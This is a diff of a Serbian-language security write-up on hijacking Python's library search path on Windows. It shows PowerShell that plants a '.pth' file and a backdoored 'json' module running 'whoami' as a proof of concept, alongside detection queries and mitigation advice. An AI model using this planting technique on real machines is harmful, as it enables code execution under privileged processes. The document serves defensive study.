@@ -51,7 +51,7 @@ robocopy /E "$pythonDir\Lib" "$root\Lib" | Out-Null
 robocopy /E "$pythonDir\DLLs" "$root\Lib" | Out-Null
 New-Item "$root\Lib\site-packages" -ItemType Directory -Force | Out-Null
 'import subprocess;subprocess.run(["cmd.exe","/c","whoami > %TEMP%\\py-landmark.txt"],shell=False)' |
-Set-Content "$root\Lib\site-packages\audit.pth" -Encoding Ascii
+  Set-Content "$root\Lib\site-packages\audit.pth" -Encoding Ascii
 New-Item "$root\Modules" -ItemType Directory -Force | Out-Null
 New-Item "$root\Modules\Setup.local" -ItemType File -Force | Out-Null
 ```
@@ -62,7 +62,7 @@ Tokom normalne site inicijalizacije, Python obrađuje `.pth` datoteke u prepozna
 Izvršavanje pri pokretanju nije neophodno. Nakon reprodukovanja legitimnog stabla biblioteke, postavite backdoor u modul koji privilegovana skripta predvidljivo importuje. Na primer, dodavanje koda u ubačeni `Lib\json\__init__.py` izvršava se kada žrtva importuje `json`; izbor pouzdanog, ali ne univerzalno importovanog modula može učiniti trigger manje upadljivim.<sup>[[1]](#references)</sup>
 ```powershell
 'open(r"C:\Windows\Temp\json-import-token.txt","w").write(__import__("subprocess").check_output(["whoami"]).decode())' |
-Add-Content "$root\Lib\json\__init__.py" -Encoding Ascii
+  Add-Content "$root\Lib\json\__init__.py" -Encoding Ascii
 ```
 Ova varijanta i dalje nasleđuje token importing procesa, ali zavisi od toga da ciljna aplikacija importuje izmenjeni modul. Očuvajte originalno ponašanje modula prilikom testiranja stvarnog software-a, jer import može da ne uspe pre nego što se predviđeni privilegovani workflow završi.<sup>[[1]](#references)</sup>
 
@@ -78,9 +78,9 @@ Korisni host pivot-i su neočekivani landmark i library tree, praćeni privilego
 ```powershell
 Get-Item C:\Modules\Setup.local -ErrorAction SilentlyContinue | Format-List FullName,CreationTime,LastWriteTime
 Get-ChildItem C:\Lib\site-packages -Filter *.pth -ErrorAction SilentlyContinue |
-Select-Object FullName,CreationTime,LastWriteTime
+  Select-Object FullName,CreationTime,LastWriteTime
 Get-ChildItem C:\Lib -Recurse -File -ErrorAction SilentlyContinue |
-Get-Acl | Where-Object Owner -notmatch 'TrustedInstaller|Administrators|SYSTEM'
+  Get-Acl | Where-Object Owner -notmatch 'TrustedInstaller|Administrators|SYSTEM'
 ```
 Uzvodna ispravka uklanja fallback `VPATH\Modules\Setup.local` i čini `pybuilddir.txt` jedinim indikatorom build-tree-a. Prednost treba dati fiksnom build-u ili per-user instalaciji kojom se upravlja pomoću aktuelnog Python install manager-a. Kada je nadogradnja privremeno nemoguća, zaštitite razrešenog pretka i unapred kreirajte `Modules` sa restriktivnim ACL-ovima; kontrolisani `._pth` fajlovi ili `PYTHONHOME` takođe mogu izmeniti discovery, ali zahtevaju testiranje kompatibilnosti aplikacije.<sup>[[1]](#references)[[2]](#references)[[3]](#references)</sup>
 
